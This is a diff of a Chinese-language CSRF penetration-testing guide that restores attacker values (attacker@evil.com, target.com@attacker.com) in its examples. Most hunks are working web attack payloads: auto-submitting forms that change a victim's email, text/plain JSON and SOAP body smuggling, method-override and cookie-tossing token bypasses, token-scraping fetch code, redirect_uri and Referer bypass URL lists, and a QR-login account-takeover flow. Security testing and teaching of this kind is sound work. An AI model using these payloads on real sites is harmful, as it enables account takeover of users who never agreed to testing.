@@ -116,7 +116,7 @@ CSRF（Cross-Site Request Forgery）利用浏览器自动携带Cookie的机制�
 5. Referer为子域名 → 是否通过？（同站应通过）
 6. Referer为target.com.attacker.com → 是否通过？（前缀/包含匹配缺陷）
 7. Referer为attacker.com/target.com（路径含） → 是否通过？（包含匹配缺陷）
-8. Referer为<EMAIL-REDACTED> → 是否通过？（@解析host为attacker.com）
+8. Referer为target.com@attacker.com → 是否通过？（@解析host为attacker.com）
 9. Origin头为空/缺失时 → 是否通过？（仅当Origin存在时校验=伪造删除Origin）
 10. Origin为null → 是否通过？（iframe sandbox/srcdoc/data: URL）
 11. Origin与Host不匹配时是否拒绝？
@@ -180,8 +180,8 @@ CSRF（Cross-Site Request Forgery）利用浏览器自动携带Cookie的机制�
 <!-- 自动提交表单 -->
 <html><body>
 <form id="csrf" action="https://target.com/api/change-email" method="POST">
-  <input type="hidden" name="email" value="<EMAIL-REDACTED>">
-  <input type="hidden" name="confirm" value="<EMAIL-REDACTED>">
+  <input type="hidden" name="email" value="attacker@evil.com">
+  <input type="hidden" name="confirm" value="attacker@evil.com">
 </form>
 <script>document.getElementById('csrf').submit();</script>
 </body></html>
@@ -209,10 +209,10 @@ CSRF（Cross-Site Request Forgery）利用浏览器自动携带Cookie的机制�
 ```html
 <!-- 方法1：enctype=text/plain（服务器容忍时，不触发预检，跨站POST可带表单体） -->
 <form action="https://target.com/api/update-profile" method="POST" enctype="text/plain">
-  <input name='{"email":"<EMAIL-REDACTED>","x":"' value='"}'>
+  <input name='{"email":"attacker@evil.com","x":"' value='"}'>
 </form>
 <script>document.forms[0].submit();</script>
-<!-- 实际提交body: {"email":"<EMAIL-REDACTED>","x":"="} -->
+<!-- 实际提交body: {"email":"attacker@evil.com","x":"="} -->
 <!-- 变体：服务器若不校验Content-Type只解析body，可构造合法JSON -->
 
 <!-- 方法2：JSON前加前缀绕过（XSSI防御反噬） -->
@@ -268,7 +268,7 @@ CSRF（Cross-Site Request Forgery）利用浏览器自动携带Cookie的机制�
 ### 3.8 SOAP/XML CSRF
 ```html
 <form action="https://target.com/soap/service" method="POST" enctype="text/plain">
-  <input name='<?xml version="1.0"?><soap:Envelope><soap:Body><ResetPassword><email><EMAIL-REDACTED></email></ResetPassword></soap:Body></soap:Envelope><!--' value='-->'>
+  <input name='<?xml version="1.0"?><soap:Envelope><soap:Body><ResetPassword><email>attacker@evil.com</email></ResetPassword></soap:Body></soap:Envelope><!--' value='-->'>
 </form>
 <script>document.forms[0].submit();</script>
 ```
@@ -337,7 +337,7 @@ E. 熵是否足够/随机源是否安全？（统计采集1000个样本分析）
   → 若攻击者可设置目标域Cookie（子域接管/CRLF注入/Cookie Tossing/HTTP与HTTPS混用），即可注入攻击者已知值
 场景B：Angular风格（XSRF-TOKEN Cookie + X-XSRF-Token Header）
   → 前端JS自动从Cookie读值放Header；攻击者先注入已知Cookie值 → 浏览器自动带正确Header → 绕过
-场景C：Token=<REDACTED>, 服务端密钥)
+场景C：Token=HMAC(CookieToken, 服务端密钥)
   → 需密钥；若HMAC验证存在"长度差异攻击/算法混淆/时序"缺陷则可绕过（见8.3节）
 ```
 
@@ -429,10 +429,10 @@ location.href = 'https://target.com/api/delete?id=123';
 1. _method=GET：form提交_method=GET，路由层当GET处理 → Token校验被跳过
    <form action="https://target.com/api/change-email" method="POST">
      <input type="hidden" name="_method" value="GET">
-     <input type="hidden" name="email" value="<EMAIL-REDACTED>">
+     <input type="hidden" name="email" value="attacker@evil.com">
    </form>
 2. HEAD-as-GET：后端把HEAD路由到GET handler（无Token校验），HEAD跨站可发
-   <img src="https://target.com/api/change-email?email=<EMAIL-REDACTED>">
+   <img src="https://target.com/api/change-email?email=attacker@evil.com">
    // 某些框架接受HEAD作为GET的响应头模式——若操作副作用在GET handler内则生效
 3. 用OPTIONS/TRACE探路：若OPTIONS也执行handler副作用（罕见）
 4. 直接改GET：`POST /api/x` → `GET /api/x?params...`，Token校验仅绑定POST即失效
@@ -467,7 +467,7 @@ location.href = 'https://target.com/api/delete?id=123';
 2. https://attacker.com/target.com          → 路径包含
 3. https://attacker.com?u=https://target.com → 查询参数包含
 4. https://attacker.com#target.com          → hash包含
-5. https://<EMAIL-REDACTED>          → @前为userinfo，host是attacker.com
+5. https://target.com@attacker.com          → @前为userinfo，host是attacker.com
 6. https://target.com.evil.com              → 前缀匹配
 7. https://target.comm.attacker.com         → 前缀+后缀字符
 8. IDN同形字（homograph）：punycode校验与显示不一致
@@ -519,7 +519,7 @@ document.cookie = "csrf_token=ATTACKER_KNOWN; Domain=.target.com; Path=/";
 </script>
 <!-- 然后在攻击者站提交表单：csrf_token=ATTACKER_KNOWN（Cookie与表单一致→通过） -->
 <form action="https://target.com/api/change-email" method="POST">
-  <input type="hidden" name="email" value="<EMAIL-REDACTED>">
+  <input type="hidden" name="email" value="attacker@evil.com">
   <input type="hidden" name="csrf_token" value="ATTACKER_KNOWN">
 </form>
 <script>document.forms[0].submit();</script>
@@ -558,12 +558,12 @@ document.cookie = "csrf_token=ATTACKER_KNOWN; Domain=.target.com; Path=/";
 fetch('https://target.com/profile', {credentials:'include'})
   .then(r => r.text()).then(t => {
     // 提取meta csrf-token 或响应中的token
-    var token = <REDACTED>"csrf-token" content="([^"]+)"/)[1];
+    var token = t.match(/name="csrf-token" content="([^"]+)"/)[1];
     // 发送带token的请求
     fetch('https://target.com/api/change-email', {
       method:'POST', credentials:'include',
       headers:{'Content-Type':'application/json','X-CSRF-Token':token},
-      body: JSON.stringify({email:'<EMAIL-REDACTED>'})
+      body: JSON.stringify({email:'attacker@evil.com'})
     });
   });
 ```
@@ -637,7 +637,7 @@ function leak(token){ /* 发送到攻击者服务器 */ }
 宽松校验模式与Payload：
 1. 前缀匹配 startsWith("https://target.com"):
    https://target.com.attacker.com/callback
-   https://<EMAIL-REDACTED>/callback
+   https://target.com@attacker.com/callback
 2. 后缀匹配 endsWith("target.com/callback"):
    https://attacker.com/target.com/callback   （攻击者托管该路径读取?code=）
 3. 子域通配过宽 /^https:\/\/.*\.target\.com$/:
@@ -719,7 +719,7 @@ ws.onopen = function() {
 <!-- 若后端直接接受POST语义映射到PATCH/DELETE（宽松路由）→ 普通form POST即可 -->
 <!-- JSON PATCH：text/plain + JSON数组体 -->
 <form action="https://target.com/api/user" method="POST" enctype="text/plain">
-  <input name='[{"op":"replace","path":"/email","value":"<EMAIL-REDACTED>"}]' value=''>
+  <input name='[{"op":"replace","path":"/email","value":"attacker@evil.com"}]' value=''>
 </form>
 ```
 **批量/幂等操作：** 搜索支持`?ids=1,2,3`批量删除/更新的GET型接口、`action=delete`参数型接口——批量接口往往遗漏Token校验。
@@ -1067,7 +1067,7 @@ xsrfprobe -u https://target.com --raw http-request.txt -p
 
 ### 扫码登录 CSRF → 账户接管
 - **认什么**：二维码登录流程回包有 `token`/`qr_key`；登录页吃 `?token=` 参数自动绑定会话；扫码确认接口无 CSRF Token 且 Cookie 是 `SameSite=Lax`
-- **打法**：攻击者不登录拿到 qr_key/token → 构造 `https://target.com/login?token=<REDACTED> 发给受害者 → 受害者已登录状态下点击该链接（等于确认扫码）→ 攻击者端 WebSocket/轮询检测到 token 绑定成功，拿到受害者会话
+- **打法**：攻击者不登录拿到 qr_key/token → 构造 `https://target.com/login?token=ATTACKER_TOKEN` 发给受害者 → 受害者已登录状态下点击该链接（等于确认扫码）→ 攻击者端 WebSocket/轮询检测到 token 绑定成功，拿到受害者会话
 - **算成**：未登录端变成对方账号，能读对方个人信息/操作
 - **假点**：token 30 秒过期来不及；点开只出码不绑会话；必须真机扫码 URL 确认无效（要先验证整个流程）
 
@@ -1079,7 +1079,7 @@ xsrfprobe -u https://target.com --raw http-request.txt -p
 
 ### Multipart CSRF 绕过 JSON Content-Type 校验
 - **认什么**：目标 API 要求 `Content-Type: application/json` 但后端框架（Spring/Express/FastAPI）同时接受 multipart 解析；有状态变更接口（改邮箱/绑手机/加管理员）
-- **打法**：HTML form 用 `enctype="multipart/form-data"`，`<input name="username" value="attacker">`。如果后端同时解析 multipart 字段为 JSON 对象，则绕过了浏览器对 `application/json` 的 preflight 要求。也可用 `enctype="text/plain"` + `name={"email":"<EMAIL-REDACTED>","x":"` + `value="}` 构造合法 JSON
+- **打法**：HTML form 用 `enctype="multipart/form-data"`，`<input name="username" value="attacker">`。如果后端同时解析 multipart 字段为 JSON 对象，则绕过了浏览器对 `application/json` 的 preflight 要求。也可用 `enctype="text/plain"` + `name={"email":"evil@x.com","x":"` + `value="}` 构造合法 JSON
 - **算成**：跨站表单提交成功触发状态变更（无需 CORS preflight）
 - **假点**：后端严格只接受 `application/json` 并拒绝 multipart/text-plain；框架开了 CSRF 中间件
 
